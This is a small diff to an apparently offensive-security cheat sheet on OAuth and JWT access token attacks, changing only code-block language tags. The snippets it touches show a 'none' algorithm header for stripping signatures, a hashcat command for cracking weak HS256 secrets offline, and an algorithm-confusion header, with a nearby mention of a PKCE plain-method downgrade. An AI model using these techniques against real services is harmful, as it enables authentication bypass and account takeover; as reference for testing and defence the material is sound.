@@ -149,19 +149,19 @@ POST /oauth/token with code_challenge_method=plain instead of S256
 <summary>JWT as Access Token Attacks</summary>
 
 {% code title="Algorithm confusion: remove signature — server may accept unsigned token" overflow="wrap" %}
-```text
+```json
 {"alg":"none"}
 ```
 {% endcode %}
 
 {% code title="Weak HS256 secret: crack JWT offline" overflow="wrap" %}
-```text
+```bash
 hashcat -m 16500 jwt_token.txt rockyou.txt
 ```
 {% endcode %}
 
 {% code title="alg confusion attack" overflow="wrap" %}
-```text
+```json
 {"alg":"HS256"}
 ```
 {% endcode %}
